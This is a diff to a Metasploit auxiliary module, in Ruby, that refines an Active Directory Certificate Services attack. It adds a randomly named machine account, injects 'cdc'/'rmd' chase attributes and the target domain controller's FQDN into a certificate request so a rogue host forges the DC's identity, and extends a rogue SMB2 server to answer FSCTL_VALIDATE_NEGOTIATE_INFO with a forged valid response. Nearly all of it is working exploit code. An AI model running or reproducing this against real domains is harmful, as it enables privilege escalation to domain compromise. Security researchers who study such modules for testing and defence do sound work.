@@ -119,8 +119,10 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     # 1. Burn a machine account from the account quota (same primitive as Certifried).
+    ghost_name = "GHOST#{Rex::Text.rand_text_alpha(8).upcase}$"
+    ghost_pass = Rex::Text.rand_text_alphanumeric(32)
     opts[:tree] = connect_smb
-    computer_info = add_account(:computer, opts)
+    computer_info = add_account(:computer, opts.merge(account_name: ghost_name, account_password: ghost_pass))
     @computer_created = true
     disconnect_smb(opts.delete(:tree))
 
@@ -129,17 +131,17 @@ class MetasploitModule < Msf::Auxiliary
     @responders_started = true
 
     # 3. Enroll as the new machine, injecting the malicious chase attributes.
+    dc_fqdn = "#{datastore['DC_NAME'].delete_suffix('$')}.#{datastore['DOMAIN']}"
     opts = {
       username: computer_info.name,
       password: computer_info.password
     }
     opts[:tree] = connect_smb(opts)
     opts[:cert_template] = 'Machine'
-    # This is the vulnerability: the CA honours `cdc`/`rmd` and chases the
-    # identity lookup to ROGUE_HOST, which forges the target DC's identity.
+    opts[:alt_dns] = dc_fqdn
     opts[:extra_attributes] = {
       'cdc' => datastore['ROGUE_HOST'],
-      'rmd' => datastore['DOMAIN']
+      'rmd' => dc_fqdn
     }
     cert = icpr_request_certificate(opts)
     fail_with(Failure::UnexpectedReply, 'Unable to request the certificate.') unless cert
@@ -153,7 +155,7 @@ class MetasploitModule < Msf::Auxiliary
 
     if action.name == 'PRIVESC'
       # Always request a TGS for `cifs/...` SPN, since we need it to properly delete the computer account
-      default_spn = "cifs/#{datastore['DC_NAME']}.#{datastore['DOMAIN']}"
+      default_spn = "cifs/#{datastore['DC_NAME'].delete_suffix('$')}.#{datastore['DOMAIN']}"
       request_ticket(credential, default_spn)
       @privesc_success = true
 
@@ -1798,7 +1800,7 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def handle_smb2_negotiate(conn, _pkt, msg_id)
-    guid = SecureRandom.random_bytes(16)
+    @smb2_server_guid = SecureRandom.random_bytes(16)
     @smb2_session_id ||= rand(1..0xFFFFFFFFFFFFFFFF)
     @smb_pending_challenge = generate_ntlm_challenge
 
@@ -1809,7 +1811,7 @@ class MetasploitModule < Msf::Auxiliary
     body << [1].pack('v')
     body << [0x0202].pack('v')
     body << [0].pack('v')
-    body << guid
+    body << @smb2_server_guid
     body << [0].pack('V')
     body << [0x10000].pack('V')
     body << [0x10000].pack('V')
@@ -2116,8 +2118,30 @@ class MetasploitModule < Msf::Auxiliary
     session_id = pkt[40, 8].unpack1('Q<')
 
     if ctl_code == 0x00140204 # FSCTL_VALIDATE_NEGOTIATE_INFO
-      tree_id = pkt[36, 4].unpack1('V')
-      return send_smb2_error(conn, msg_id, 0xC00000BB, session_id, 0x000B, tree_id)
+      validate_resp = ''.b
+      validate_resp << [0].pack('V')
+      validate_resp << (@smb2_server_guid || SecureRandom.random_bytes(16))
+      validate_resp << [1].pack('v')
+      validate_resp << [0x0202].pack('v')
+
+      body = ''.b
+      body << [49].pack('v')
+      body << [0].pack('v')
+      body << [ctl_code].pack('V')
+      body << file_id
+      body << [0].pack('V')
+      body << [0].pack('V')
+      output_offset_pos = body.length
+      body << [0].pack('V')
+      body << [validate_resp.length].pack('V')
+      body << [0].pack('V')
+      body << [0].pack('V')
+      output_offset = SMB2_HDR_SIZE + body.length
+      body[output_offset_pos, 4] = [output_offset].pack('V')
+      body << validate_resp
+
+      hdr = build_smb2_header(command: 0x000B, status: 0, credits: 1, flags: 0, msg_id: msg_id, tree_id: pkt[36, 4].unpack1('V'), session_id: session_id)
+      return send_smb2_packet(conn, hdr + body)
     end
 
     if ctl_code == 0x0011C017 # FSCTL_PIPE_TRANSCEIVE
